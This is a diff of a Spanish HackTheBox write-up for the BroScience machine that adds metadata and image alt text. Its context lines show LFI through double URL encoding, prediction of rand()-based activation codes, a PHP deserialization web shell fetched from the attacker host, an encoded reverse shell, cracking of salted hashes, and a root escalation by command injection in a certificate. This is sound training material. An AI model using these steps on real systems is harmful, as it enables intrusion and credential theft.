@@ -2,18 +2,18 @@
 draft = false
 date = 2026-06-05T19:58:38Z
 title = "Broscience Machine - HackTheBox"
-description = ""
+kind = "machine"
+os = "Linux"
+difficulty = "Medium"
+description = "Writeup de BroScience (HTB, Medium): LFI con doble codificación URL, predicción de códigos de activación generados con rand(), deserialización insegura en PHP y escalada por inyección de comandos en un script de renovación de certificados."
 slug = ""
 authors = []
-tags = []
+tags = ["LFI", "InsecureDeserialization", "PostgreSQL", "SaltedHashes"]
 categories = []
 externalLink = ""
 series = []
 +++
 
------------------------------
-- Tags: #Linux #LFI #InsecureDeserialization #PostgreSQL #SaltedHashes
-----------------
 
 # Introducción
 
@@ -28,7 +28,7 @@ nmap -p- --open -sS -vvv --min-rate 5000 -n -Pn 10.129.228.129 -oG allPorts
 
 Obteniendo los siguientes puertos abiertos:
 
-<img src="/images/Pasted image 20260604174047.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración Nmap" width="289" height="68" decoding="async" src="/images/Pasted image 20260604174047.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 A continuación, realizamos un escaneo de versiones y scripts sobre los puertos identificados:
 
@@ -36,39 +36,39 @@ A continuación, realizamos un escaneo de versiones y scripts sobre los puertos 
 nmap -p22,80,512,513,514 -sCV 10.129.228.129 -oN portServices
 ```
 
-<img src="/images/Pasted image 20260604174155.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración Nmap" width="729" height="378" loading="lazy" decoding="async" src="/images/Pasted image 20260604174155.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Durante la enumeración se identifica el dominio `broscience.htb`, asociado al servicio web. Por ello, añadimos la entrada correspondiente en nuestro archivo `/etc/hosts`.
 
-<img src="/images/Pasted image 20260604174319.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración Nmap" width="382" height="60" loading="lazy" decoding="async" src="/images/Pasted image 20260604174319.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Enumeración HTTP
 
 Comenzamos la enumeración del servicio web. Al acceder a la aplicación observamos la siguiente página:
 
-<img src="/images/Pasted image 20260604174348.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="1915" height="483" loading="lazy" decoding="async" src="/images/Pasted image 20260604174348.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 La aplicación dispone de una funcionalidad de inicio de sesión.
 
-<img src="/images/Pasted image 20260604174641.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="863" height="329" loading="lazy" decoding="async" src="/images/Pasted image 20260604174641.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Además, permite el registro de nuevos usuarios y ofrece funcionalidades adicionales.
 
-<img src="/images/Pasted image 20260604174657.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="869" height="366" loading="lazy" decoding="async" src="/images/Pasted image 20260604174657.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Analizando la estructura de la aplicación mediante `Burp Suite`, destaca especialmente el directorio `includes`.
 
-<img src="/images/Pasted image 20260604174623.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="646" height="668" loading="lazy" decoding="async" src="/images/Pasted image 20260604174623.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 El servidor web permite el listado de directorios en la ruta `/includes/`, exponiendo archivos internos como `db_connect.php`, `utils.php` y otros. Esta información facilita la enumeración de la aplicación y puede ayudar a identificar vectores de ataque adicionales.
 
-<img src="/images/Pasted image 20260604175123.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="530" height="414" loading="lazy" decoding="async" src="/images/Pasted image 20260604175123.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Aunque los archivos PHP no exponen su código fuente debido a que son interpretados por el servidor, el archivo `img.php` genera mensajes de error que revelan información interna de la aplicación. Entre los datos filtrados se encuentra el parámetro `path`, utilizado por el script para procesar solicitudes.
 
 Esta divulgación de información puede resultar útil para identificar vulnerabilidades adicionales.
 
-<img src="/images/Pasted image 20260604175345.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Enumeración HTTP" width="583" height="141" loading="lazy" decoding="async" src="/images/Pasted image 20260604175345.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Explotando LFI
 
@@ -78,7 +78,7 @@ Si realizamos la siguiente petición, la aplicación detecta el intento de acces
 curl -s -k "https://broscience.htb/includes/img.php?path=/etc/passwd"
 ```
 
-<img src="/images/Pasted image 20260604182606.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotando LFI" width="609" height="64" loading="lazy" decoding="async" src="/images/Pasted image 20260604182606.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Para evadir esta validación, aplicamos una doble codificación URL (`double URL encoding`) a la ruta solicitada:
 
@@ -88,7 +88,7 @@ curl -s -k "https://broscience.htb/includes/img.php?path=%25%32%66%25%32%65%25%3
 
 La técnica resulta efectiva, permitiendo la lectura arbitraria de archivos del sistema.
 
-<img src="/images/Pasted image 20260604182753.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotando LFI" width="726" height="693" loading="lazy" decoding="async" src="/images/Pasted image 20260604182753.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Aprovechando esta vulnerabilidad, descargamos el archivo `utils.php` para analizar su código fuente:
 
@@ -98,7 +98,7 @@ curl -s -k "https://broscience.htb/includes/img.php?path=%25%32%66%25%32%65%25%3
 
 # Generando código de activación
 
-<img src="/images/Pasted image 20260604185237.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="686" height="607" loading="lazy" decoding="async" src="/images/Pasted image 20260604185237.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Tras revisar el código fuente, se identificó que los códigos de activación son generados mediante la función `generate_activation_code()`, la cual utiliza `rand()` para seleccionar 32 caracteres de forma pseudoaleatoria. Además, el generador es inicializado mediante `srand(time())`, utilizando como semilla la marca temporal actual del servidor.
 
@@ -123,7 +123,7 @@ Con esta información, registramos una nueva cuenta para estimar el instante exa
 
 Enviamos la siguiente petición:
 
-<img src="/images/Pasted image 20260604191651.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="531" height="319" loading="lazy" decoding="async" src="/images/Pasted image 20260604191651.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 La respuesta del servidor indica que la cuenta ha sido creada correctamente e incluye la cabecera:
 
@@ -131,11 +131,11 @@ La respuesta del servidor indica que la cuenta ha sido creada correctamente e in
 Date: Thu, 04 Jun 2026 23:16:32 GMT
 ```
 
-<img src="/images/Pasted image 20260604191732.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="607" height="260" loading="lazy" decoding="async" src="/images/Pasted image 20260604191732.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Utilizando esta marca temporal como semilla, reproducimos localmente el algoritmo y obtenemos el siguiente código de activación para la cuenta recién creada:
 
-<img src="/images/Pasted image 20260604191844.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="838" height="312" loading="lazy" decoding="async" src="/images/Pasted image 20260604191844.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Finalmente, enviamos el código generado al endpoint de activación:
 
@@ -145,13 +145,13 @@ https://broscience.htb/activate.php?code=9R9DnjtpJLFdJ8QabMK4K2eRJ01eBvXD
 
 La activación se completa correctamente.
 
-<img src="/images/Pasted image 20260604192014.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando código de activación" width="808" height="162" loading="lazy" decoding="async" src="/images/Pasted image 20260604192014.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Explotación de Deserialización Insegura
 
 Tras iniciar sesión, la aplicación establece dos cookies. La más interesante es `user-prefs`.
 
-<img src="/images/Pasted image 20260604203013.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="584" height="297" loading="lazy" decoding="async" src="/images/Pasted image 20260604203013.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Si recordamos el código presente en `utils.php`, la función `get_theme()` deserializa el contenido de la cookie `user-prefs` mediante `unserialize()`:
 
@@ -197,23 +197,23 @@ Cuando la aplicación procesa la cookie y ejecuta `unserialize()`, PHP reconstru
 
 El script completo y su resultado se muestran a continuación:
 
-<img src="/images/Pasted image 20260604203550.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1723" height="282" loading="lazy" decoding="async" src="/images/Pasted image 20260604203550.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 A continuación, alojamos una web shell en nuestro equipo atacante con el nombre `shell.php`:
 
-<img src="/images/Pasted image 20260604203626.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="481" height="80" loading="lazy" decoding="async" src="/images/Pasted image 20260604203626.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Posteriormente, iniciamos un servidor HTTP para que el sistema objetivo pueda descargar el archivo remoto.
 
-<img src="/images/Pasted image 20260604203803.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="626" height="109" loading="lazy" decoding="async" src="/images/Pasted image 20260604203803.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Después, sustituimos el valor de la cookie `user-prefs` por la cadena serializada maliciosa:
 
-<img src="/images/Pasted image 20260604203706.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="594" height="135" loading="lazy" decoding="async" src="/images/Pasted image 20260604203706.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Tras recargar la página, el servidor realiza una petición hacia nuestro equipo atacante.
 
-<img src="/images/Pasted image 20260604203825.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="763" height="145" loading="lazy" decoding="async" src="/images/Pasted image 20260604203825.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Finalmente, accedemos al archivo generado en el servidor web:
 
@@ -223,7 +223,7 @@ curl -s -k "https://broscience.htb/shell.php?0=ls"
 
 Confirmando la obtención de ejecución remota de comandos (RCE):
 
-<img src="/images/Pasted image 20260604203918.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="558" height="355" loading="lazy" decoding="async" src="/images/Pasted image 20260604203918.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Para obtener una shell interactiva, nos ponemos en escucha con `penelope` en el puerto `4455`:
 
@@ -231,7 +231,7 @@ Para obtener una shell interactiva, nos ponemos en escucha con `penelope` en el 
 penelope -p 4455
 ```
 
-<img src="/images/Pasted image 20260604204913.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1187" height="151" loading="lazy" decoding="async" src="/images/Pasted image 20260604204913.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 A continuación, ejecutamos el siguiente comando a través de la web shell para obtener una reverse shell:
 
@@ -241,13 +241,13 @@ curl -s -k "https://broscience.htb/shell.php?0=printf+KGJhc2ggPiYgL2Rldi90Y3AvMT
 
 Como resultado, obtenemos una shell interactiva como el usuario `www-data`.
 
-<img src="/images/Pasted image 20260604205005.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Explotación de Deserialización Insegura" width="1159" height="148" loading="lazy" decoding="async" src="/images/Pasted image 20260604205005.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Movimiento lateral
 
 Al revisar el archivo `/var/www/html/includes/db_connect.php`, encontramos información sensible, incluyendo credenciales de acceso a la base de datos y el valor de la `salt` utilizada por la aplicación.
 
-<img src="/images/Pasted image 20260604210730.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="1131" height="298" loading="lazy" decoding="async" src="/images/Pasted image 20260604210730.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Con esta información podemos conectarnos a la base de datos PostgreSQL mediante las credenciales recuperadas:
 
@@ -255,7 +255,7 @@ Con esta información podemos conectarnos a la base de datos PostgreSQL mediante
 psql -h localhost -p 5432 --username=dbuser -W broscience
 ```
 
-<img src="/images/Pasted image 20260604211228.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="1033" height="108" loading="lazy" decoding="async" src="/images/Pasted image 20260604211228.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Una vez dentro de la base de datos, podemos listar las tablas existentes utilizando el siguiente comando:
 
@@ -263,7 +263,7 @@ Una vez dentro de la base de datos, podemos listar las tablas existentes utiliza
 \dt
 ```
 
-<img src="/images/Pasted image 20260604211528.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="422" height="183" loading="lazy" decoding="async" src="/images/Pasted image 20260604211528.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Entre las tablas identificadas destaca `users`, por lo que procedemos a examinar su estructura:
 
@@ -273,7 +273,7 @@ Entre las tablas identificadas destaca `users`, por lo que procedemos a examinar
 
 Observamos que contiene, entre otras, las columnas `username` y `password`.
 
-<img src="/images/Pasted image 20260604211545.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="989" height="264" loading="lazy" decoding="async" src="/images/Pasted image 20260604211545.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Para recuperar los datos almacenados en dichas columnas ejecutamos la siguiente consulta:
 
@@ -281,7 +281,7 @@ Para recuperar los datos almacenados en dichas columnas ejecutamos la siguiente 
 select username,password from users;
 ```
 
-<img src="/images/Pasted image 20260604211651.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="547" height="203" loading="lazy" decoding="async" src="/images/Pasted image 20260604211651.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 La consulta devuelve los hashes de las contraseñas de los usuarios registrados. Exportamos esta información a nuestra máquina local para intentar descifrarlos, teniendo en cuenta que la aplicación utiliza la `salt`:
 
@@ -297,7 +297,7 @@ usuario:$dynamic_4$hash_en_md5$salt
 
 El archivo final queda de la siguiente manera:
 
-<img src="/images/Pasted image 20260604212334.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="646" height="166" loading="lazy" decoding="async" src="/images/Pasted image 20260604212334.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 A continuación, ejecutamos `John the Ripper` utilizando el formato adecuado:
 
@@ -307,11 +307,11 @@ john --format=dynamic_4 --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
 
 Obteniendo las contraseñas de tres usuarios:
 
-<img src="/images/Pasted image 20260604212412.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="1028" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20260604212412.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Al enumerar los usuarios existentes en el sistema observamos que existe la cuenta `bill`.
 
-<img src="/images/Pasted image 20260604212455.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="777" height="127" loading="lazy" decoding="async" src="/images/Pasted image 20260604212455.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Probamos las credenciales recuperadas mediante `SSH`:
 
@@ -325,11 +325,11 @@ ssh bill@broscience.htb
 
 La autenticación es exitosa y obtenemos acceso al sistema como el usuario `bill`.
 
-<img src="/images/Pasted image 20260604212621.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="800" height="341" loading="lazy" decoding="async" src="/images/Pasted image 20260604212621.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Con acceso a la cuenta de `bill`, ya es posible recuperar la flag de usuario:
 
-<img src="/images/Pasted image 20260604213706.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Movimiento lateral" width="333" height="73" loading="lazy" decoding="async" src="/images/Pasted image 20260604213706.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Escalada de privilegios
 
@@ -337,7 +337,7 @@ Utilizamos `pspy` para monitorizar los procesos ejecutados en la máquina objeti
 
 Tras observar el sistema durante algunos minutos, identificamos un proceso que se ejecuta periódicamente:
 
-<img src="/images/Pasted image 20260605150409.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Escalada de privilegios" width="925" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20260605150409.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 El comando ejecutado es el siguiente:
 
@@ -436,7 +436,7 @@ El certificado procesado periódicamente por el script corresponde a:
 /home/bill/Certs/broscience.crt
 ```
 
-<img src="/images/Pasted image 20260605152843.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="1019" height="69" loading="lazy" decoding="async" src="/images/Pasted image 20260605152843.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Como el usuario `bill` posee permisos de escritura sobre dicho directorio, podemos reemplazar el certificado legítimo por uno controlado por nosotros:
 
@@ -450,13 +450,13 @@ El campo relevante para la explotación es `Common Name (CN)`. Por tanto, introd
 chmod u+s /bin/bash
 ```
 
-<img src="/images/Pasted image 20260605153202.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="1091" height="417" loading="lazy" decoding="async" src="/images/Pasted image 20260605153202.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Una vez reemplazado el certificado, únicamente debemos esperar a que la tarea programada ejecutada por `root` procese el archivo.
 
 Después de unos instantes, verificamos que el bit SUID ha sido establecido correctamente:
 
-<img src="/images/Pasted image 20260605153252.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="501" height="49" loading="lazy" decoding="async" src="/images/Pasted image 20260605153252.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 Finalmente, obtenemos una shell con privilegios de `root` ejecutando:
 
@@ -466,7 +466,7 @@ bash -p
 
 Con ello obtenemos acceso completo al sistema y podemos recuperar la flag `root.txt`.
 
-<img src="/images/Pasted image 20260605153339.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Broscience Machine: Generando un certificado malicioso" width="561" height="102" loading="lazy" decoding="async" src="/images/Pasted image 20260605153339.png" style="width:100%; height:auto; display:block; margin:auto;">
 
 # Conclusión
 
